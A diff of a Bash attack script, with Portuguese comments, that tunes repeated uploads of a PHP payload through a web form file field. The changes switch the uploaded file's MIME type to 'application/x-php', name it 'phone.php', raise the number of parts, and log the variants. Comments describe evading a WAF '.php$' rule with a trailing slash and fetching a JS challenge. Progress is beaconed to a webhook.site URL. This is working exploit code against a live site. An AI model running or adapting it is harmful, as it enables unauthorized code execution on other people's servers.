@@ -22,7 +22,7 @@ UA="Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Ge
 WH="https://webhook.site/f8908dc3-219f-4545-bb40-9ef0285c80ad"
 OUT=/tmp/rvgcanary; mkdir -p "$OUT"
 NPARTS=61
-TBUDGET=3600
+TBUDGET=5400
 log(){ echo "[$(date -u +%H:%M:%S)] $*" | tee -a "$OUT/canary.log"; }
 beacon(){ curl -s --max-time 8 -X POST -H 'Content-Type: text/plain' --data-binary "$*" "$WH" -o /dev/null 2>/dev/null; }
 unlock(){ curl -s --max-time 15 -A "$UA" -H "Referer: $BASE/" "$BASE/hcdn-cgi/jschallenge" -o "$OUT/ext.js" 2>/dev/null; }
@@ -143,14 +143,16 @@ warmup(){
 
 IDX="${1:-0}"
 
-# Round 3 matriz: idx0 = 61 partes cru (ticket dinheiro) | idx1 = 61 formatado
-# (controle A/B do phone) | idx2 = 400 partes cru (capacidade).
+# Round 4 matriz (apos R3: phone com PARENTESIS revalida; MIME adivinhado pelo
+# curl morre em "file type not allowed"; receita dezembro/sweep.html = phone cru +
+# File type "application/x-php"): idx0 = 400 x-php (ticket dinheiro) | idx1 = 400
+# octet-stream (fallback MIME) | idx2 = 61 x-php (controle menor).
 case "$IDX" in
-  1) NPARTS=61; PHONEV="(62)99999-9999";;
-  2) NPARTS=400; PHONEV="62999999999";;
-  *) NPARTS=61; PHONEV="62999999999";;
+  1) NPARTS=400; PHONEV="62999999999"; PHPTYPE="application/octet-stream";;
+  2) NPARTS=61;  PHONEV="62999999999"; PHPTYPE="application/x-php";;
+  *) NPARTS=400; PHONEV="62999999999"; PHPTYPE="application/x-php";;
 esac
-log "variante: idx=$IDX NPARTS=$NPARTS PHONE=$PHONEV"
+log "variante: idx=$IDX NPARTS=$NPARTS PHONE=$PHONEV TYPE=$PHPTYPE"
 
 log "=== CANARY START ==="
 beacon "canary-start ts=$(date -u +%s) idx=$IDX"
@@ -179,7 +181,7 @@ E0=$(printf '%08x' "$(date +%s)")
 log "epoch pre-upload: $E0 (idx=$IDX)"
 
 POSTARGS=()
-for i in $(seq 1 $NPARTS); do POSTARGS+=(-F "form_fields[field_57eeea8][]=@$OUT/payload.php;filename=canary.php "); done
+for i in $(seq 1 $NPARTS); do POSTARGS+=(-F "form_fields[field_57eeea8][]=@$OUT/payload.php;filename=phone.php;type=$PHPTYPE"); done
 
 post_upload(){
   # BARRA final: escapa a ancora .php$ do WAF (browser provou: sem barra = 403
